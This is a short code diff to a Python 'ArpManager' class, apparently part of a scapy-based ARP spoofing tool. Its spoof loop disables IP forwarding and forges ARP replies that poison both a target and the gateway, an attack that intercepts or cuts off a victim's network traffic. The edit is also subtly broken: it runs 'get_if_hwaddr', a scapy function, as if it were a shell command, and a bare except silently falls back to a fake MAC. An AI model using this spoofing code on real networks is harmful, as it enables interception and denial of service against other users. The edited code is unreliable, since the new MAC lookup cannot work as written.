@@ -273,8 +273,14 @@ class ArpManager:
     def _spoof_loop(self, ip, mac):
         self._toggle_ip_forwarding(enable=False)
         
-        # Use real MAC address from interface to avoid crashes
-        real_mac = conf.mac
+        # Get the interface's real MAC address
+        import subprocess
+        try:
+            result = subprocess.run(['get_if_hwaddr', conf.iface], capture_output=True, text=True)
+            real_mac = result.stdout.strip()
+        except:
+            # Fallback MAC if command fails
+            real_mac = '00:11:22:33:44:55'
         
         pkt_target = Ether(dst=mac)/ARP(op=2, pdst=ip, hwdst=mac, psrc=self.gateway_ip, hwsrc=real_mac)
         pkt_gateway = Ether(dst=self.gateway_mac)/ARP(op=2, pdst=self.gateway_ip, hwdst=self.gateway_mac, psrc=ip, hwsrc=real_mac)
